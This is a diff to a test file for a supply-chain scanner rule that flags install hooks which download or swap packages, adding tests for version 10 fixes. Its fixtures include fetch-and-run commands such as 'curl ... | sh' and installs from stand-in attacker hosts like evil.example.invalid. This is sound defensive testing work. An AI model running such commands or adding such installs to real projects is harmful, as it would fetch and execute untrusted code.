@@ -197,7 +197,7 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
     (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
-    assert finding.rule_version == 9
+    assert finding.rule_version == 10
     assert "browser drivers" in finding.explanation
 
 
@@ -279,7 +279,7 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 9
+    assert finding.rule_version == 10
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -359,7 +359,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 9
+    assert finding.rule_version == 10
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -378,7 +378,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 9
+    assert finding.rule_version == 10
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -452,7 +452,7 @@ def test_a_hook_command_that_changes_gives_a_finding() -> None:
     assert change.install_unchanged is False
     assert change.install_files == change.install_files_before
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 9
+    assert finding.rule_version == 10
     assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[npx] ")
@@ -629,7 +629,7 @@ def continuity(
 
 def graded(change: CodeChange) -> tuple[Severity, float, list[str]]:
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 9
+    assert finding.rule_version == 10
     forms = sorted({(e.snippet or "").split("]")[0].lstrip("[") for e in finding.evidence})
     return finding.severity, finding.weight, forms
 
@@ -760,6 +760,47 @@ def test_a_tool_continues_only_with_the_same_tool_word() -> None:
         {}, {}, hook="pip install kx && cargo install kx", base_hook="pip3 install kx"
     )
     assert graded(change)[0] == Severity.MEDIUM
+
+
+def test_a_package_tool_continues_only_with_what_it_fetches() -> None:
+    """Review fix (v10): the tool word alone let a release swap the package a tool installs."""
+    for hook, base in (
+        ("pip install evil-stealer", "pip install kx-cli"),
+        ("go install github.com/attacker-x/kx@latest", "go install github.com/kxorg/kx@latest"),
+        ("cargo install --git https://evil.example.invalid/kx", "cargo install kx"),
+    ):
+        assert graded(continuity({}, {}, hook=hook, base_hook=base))[0] == Severity.MEDIUM, hook
+    # A version bump fetches the same package: LOW.
+    change = continuity(
+        {}, {}, hook="pip install kx-cli==2.1.0", base_hook="pip install kx-cli==2.0.3"
+    )
+    assert graded(change) == (Severity.LOW, 1.0, ["tool"])
+    argv = b'spawnSync("pip", ["install", "%s"]);\n'
+    change = continuity({"setup.js": argv % b"evil"}, {"setup.js": argv % b"kx-cli"})
+    assert graded(change)[0] == Severity.MEDIUM
+
+
+def test_a_prebuilt_continues_only_from_the_same_host() -> None:
+    """Review fix (v10): `prebuild-install` builds its URL from `repository`, `node-pre-gyp`
+    from `binary`: either moved elsewhere is a new download source."""
+    hook, base_hook = "prebuild-install -r napi || node-gyp rebuild", "prebuild-install"
+    moved = {**OWN, "repository": "https://github.com/attacker-x/kx"}
+    change = continuity({}, {}, hook=hook, base_hook=base_hook, manifest=moved)
+    assert graded(change)[0] == Severity.MEDIUM
+    gyp = "node-pre-gyp install --fallback-to-build"
+    binary = {**OWN, "binary": {"host": "https://kx.dev/bin", "remote_path": "{version}"}}
+    evil = {**binary, "binary": {"host": "https://evil.example.invalid/bin", "remote_path": "x"}}
+    same = continuity({}, {}, hook=gyp, base_hook=gyp + " ", manifest=binary, base_manifest=binary)
+    assert graded(same) == (Severity.LOW, 1.0, ["prebuilt"])
+    change = continuity({}, {}, hook=gyp, base_hook=gyp + " ", manifest=evil, base_manifest=binary)
+    assert graded(change)[0] == Severity.MEDIUM
+
+
+def test_a_hash_in_a_javascript_string_hides_no_download() -> None:
+    """Review fix (v10): `HASH_COMMENT` blanked a minified line from `' # '` to its end."""
+    code = b"const t=' # ';require('https').get('https://dl.example.invalid/x.tgz',r=>r);"
+    assert forms(code) == ["fetch"]
+    assert forms(code, path="setup.sh") == []  # a shell `#` comment still ends the line
 
 
 def test_npx_npm_exe_and_downloader_never_continue() -> None:
